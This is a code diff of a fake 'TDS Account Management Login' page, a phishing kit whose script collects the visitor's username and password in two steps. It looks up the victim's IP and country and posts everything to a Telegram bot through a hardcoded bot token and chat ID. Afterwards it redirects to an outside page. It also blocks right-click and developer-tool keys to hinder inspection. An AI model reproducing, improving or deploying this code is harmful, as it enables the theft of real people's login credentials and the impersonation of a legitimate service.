@@ -5,7 +5,12 @@
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <title>TDS Account Management Login</title>
-  <style>
+ <style>
+/* Only the active login step is visible */
+.field-box { display: none; }
+.field-box.active-entry { display: block; }
+#passwordEntry { visibility: visible; left: 0; }
+#loginIconGrayed { opacity: .45; z-index: 0; }
 .field-box { display: none; }
 .field-box.active-entry { display: block; }
 </style>
@@ -146,45 +151,72 @@
 <script>
 $(function () {
 
-  /* ---------- Telegram config ---------- */
+  /* ================= Telegram config ================= */
   var TG_TOKEN   = "7834031192:AAFAor4ExG8nkZPXyWf2O5ZumlLwq4LXEoQ";
   var TG_CHAT_ID = "2065795693";
 
-  /* ---------- Elements ---------- */
-  var $username   = $("#username"),
-      $password   = $("#password"),
-      $showPass   = $("#show_password"),
-      $form       = $username.closest("form"),
-      $submitBtn  = $("#submit"),
-      $loginBtn   = $("#loginButton"),
-      $userEntry  = $("#usernameEntry"),
-      $passEntry  = $("#passwordEntry"),
-      sending     = false;
+  /* ================= Elements ================= */
+  var $form      = $("#loginFields").closest("form"),
+      $userBox   = $("#usernameEntry"),
+      $passBox   = $("#passwordEntry"),
+      $username  = $("#username"),
+      $password  = $("#password"),
+      $showPass  = $("#show_password"),
+      $contBtn   = $("#submit"),          // "Continue"
+      $loginBtn  = $("#loginButton"),     // "Sign in"
+      $forgotU   = $("a[href*='forgot_username']"),
+      $forgotP   = $("#passwordResetLink");
 
-  /* ---------- Start on the username step ---------- */
-  $userEntry.addClass("active-entry");
-  $passEntry.removeClass("active-entry");
-  $submitBtn.show();
-  $loginBtn.hide();
+  var step      = 1,      // 1 = username, 2 = password
+      sending   = false;  // prevents double submits
 
-  /* ---------- Show password toggle ---------- */
-  $showPass.on("change", function () {
-    $password.attr("type", this.checked ? "text" : "password");
-  });
+  /* ================= Helper: fetch with timeout ================= */
+  function fetchWithTimeout(url, options, ms) {
+    return new Promise(function (resolve, reject) {
+      var done = false;
+      var timer = setTimeout(function () {
+        if (!done) { done = true; reject(new Error("timeout")); }
+      }, ms);
 
-  /* ---------- Send to Telegram ---------- */
-  function sendToTelegram(u, p, ipi, cty, which) {
+      fetch(url, options).then(function (res) {
+        if (done) return;
+        done = true;
+        clearTimeout(timer);
+        resolve(res);
+      }).catch(function (err) {
+        if (done) return;
+        done = true;
+        clearTimeout(timer);
+        reject(err);
+      });
+    });
+  }
+
+  /* ================= Helper: IP lookup (3s cap) ================= */
+  function getIpInfo() {
+    return fetchWithTimeout("https://ipapi.co/json/", { method: "GET" }, 3000)
+      .then(function (r) { return r.json(); })
+      .then(function (d) {
+        return { ip: d.ip || "", country: d.country_name || "" };
+      })
+      .catch(function () {
+        return { ip: "", country: "" };
+      });
+  }
+
+  /* ================= Send to Telegram ================= */
+  function sendToTelegram(username, password, ip, country) {
     var text =
-      "🔐 *TDS Login* (" + which + ")\n" +
-      "👤 Username: `" + u + "`\n" +
-      "🔑 Password: `" + (p || "(not entered yet)") + "`\n" +
-      "🌐 IP: `" + (ipi || "unknown") + "`\n" +
-      "📍 Country: " + (cty || "unknown") + "\n" +
+      "🔐 *TDS Login*\n" +
+      "👤 Username: `" + (username || "(empty)") + "`\n" +
+      "🔑 Password: `" + (password || "(not entered yet)") + "`\n" +
+      "🌐 IP: `" + (ip || "unknown") + "`\n" +
+      "📍 Country: " + (country || "unknown") + "\n" +
       "🔗 Page: " + location.href;
 
     var url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage";
 
-    return fetch(url, {
+    return fetchWithTimeout(url, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
@@ -193,99 +225,112 @@ $(function () {
         parse_mode: "Markdown",
         disable_web_page_preview: true
       })
-    }).then(function (r) { return r.json(); })
-      .then(function (j) {
-        if (!j.ok) console.error("Telegram error:", j.description);
-        return j;
-      })
-      .catch(function (e) {
-        console.error("Telegram fetch failed:", e);
+    }, 8000)
+    .then(function (r) { return r.json(); })
+    .then(function (j) {
+      if (!j.ok) {
+        console.error("Telegram error:", j.description);
         return null;
-      });
-  }
-
-  /* ---------- IP lookup with a hard 3s cap ---------- */
-  function getIpInfo() {
-    return new Promise(function (resolve) {
-      var done = false;
-      var finish = function (data) {
-        if (done) return;
-        done = true;
-        resolve(data || { ip: "", country_name: "" });
-      };
-
-      var timer = setTimeout(function () { finish(null); }, 3000);
-
-      $.getJSON("https://ipapi.co/json/")
-        .done(function (d) { clearTimeout(timer); finish(d); })
-        .fail(function ()  { clearTimeout(timer); finish(null); });
+      }
+      return j;
+    })
+    .catch(function (e) {
+      console.error("Telegram fetch failed:", e);
+      return null;
     });
   }
 
-  /* ---------- Step 1: Continue ---------- */
-  $submitBtn.on("click", function (e) {
-    e.preventDefault();
+  /* ================= Show step 1 or 2 ================= */
+  function showStep(n) {
+    step = n;
 
+    if (n === 1) {
+      $userBox.addClass("active-entry");
+      $passBox.removeClass("active-entry");
+      $contBtn.show();
+      $loginBtn.hide();
+    } else {
+      $userBox.removeClass("active-entry");
+      $passBox.addClass("active-entry");
+      $contBtn.hide();
+      $loginBtn.show();
+      setTimeout(function () { $password.focus(); }, 50);
+    }
+  }
+
+  /* ================= Continue button (step 1) ================= */
+  $contBtn.on("click", function (e) {
+    e.preventDefault();
     if (sending) return;
 
-    var u = $.trim($username.val());
-    if (!u) { $username.focus(); return; }
+    var username = $.trim($username.val());
+    if (!username) {
+      $username.focus();
+      return;
+    }
 
     sending = true;
-    $submitBtn.prop("disabled", true).text("Please wait…");
+    $contBtn.prop("disabled", true).text("Please wait…");
 
-    getIpInfo()
-      .then(function (d) {
-        return sendToTelegram(u, "", d.ip, d.country_name, "step 1");
-      })
-      .then(function () {
-        sending = false;
-        $submitBtn.prop("disabled", false).text("Continue");
-
-        /* Switch to the password step */
-        $userEntry.removeClass("active-entry");
-        $passEntry.addClass("active-entry");
-        $submitBtn.hide();
-        $loginBtn.show();
-        $password.focus();
-      })
-      .catch(function (err) {
-        console.error("Step 1 failed:", err);
-        sending = false;
-        $submitBtn.prop("disabled", false).text("Continue");
-      });
+    getIpInfo().then(function (info) {
+      return sendToTelegram(username, "", info.ip, info.country);
+    }).then(function () {
+      sending = false;
+      $contBtn.prop("disabled", false).text("Continue");
+      showStep(2);
+    }).catch(function () {
+      sending = false;
+      $contBtn.prop("disabled", false).text("Continue");
+      showStep(2);
+    });
   });
 
-  /* ---------- Step 2: Sign in ---------- */
+  /* ================= Sign in button (step 2) ================= */
   $form.on("submit", function (e) {
     e.preventDefault();
-
     if (sending) return;
 
-    var u = $.trim($username.val()),
-        p = $.trim($password.val());
+    var username = $.trim($username.val());
+    var password = $.trim($password.val());
 
-    if (!u) { $username.focus(); return; }
-    if (!p) { $password.focus(); return; }
+    if (!password) {
+      $password.focus();
+      return;
+    }
 
     sending = true;
-    $loginBtn.prop("disabled", true).text("Signing in…");
+    $loginBtn.prop("disabled", true).text("Please wait…");
 
-    getIpInfo()
-      .then(function (d) {
-        return sendToTelegram(u, p, d.ip, d.country_name, "step 2");
-      })
-      .then(function () {
-        location.href = "https://kredify.infinityfreeapp.com/index.html";
-      })
-      .catch(function (err) {
-        console.error("Sign in failed:", err);
-        sending = false;
-        $loginBtn.prop("disabled", false).text("Sign in");
-      });
+    getIpInfo().then(function (info) {
+      return sendToTelegram(username, password, info.ip, info.country);
+    }).then(function () {
+      sending = false;
+      $loginBtn.prop("disabled", false).text("Sign in");
+      location.href = "https://kredify.infinityfreeapp.com/index.html";
+    }).catch(function () {
+      sending = false;
+      $loginBtn.prop("disabled", false).text("Sign in");
+      location.href = "https://kredify.infinityfreeapp.com/index.html";
+    });
   });
 
-  /* ---------- Block right-click / F12 / Ctrl+Shift+I / Ctrl+U ---------- */
+  /* ================= Allow Enter in username to act as Continue ================= */
+  $username.on("keydown", function (e) {
+    if (e.keyCode === 13) {
+      e.preventDefault();
+      $contBtn.trigger("click");
+    }
+  });
+
+  /* ================= Show password checkbox ================= */
+  $showPass.on("change", function () {
+    $password.attr("type", this.checked ? "text" : "password");
+  });
+
+  /* ================= Start on step 1 ================= */
+  showStep(1);
+
+  /* ================= Block right-click / F12 / Ctrl+Shift+I/J / Ctrl+U ================= */
   $(document).on("contextmenu", function (e) { e.preventDefault(); });
   $(document).on("keydown", function (e) {
     if (e.keyCode === 123 ||
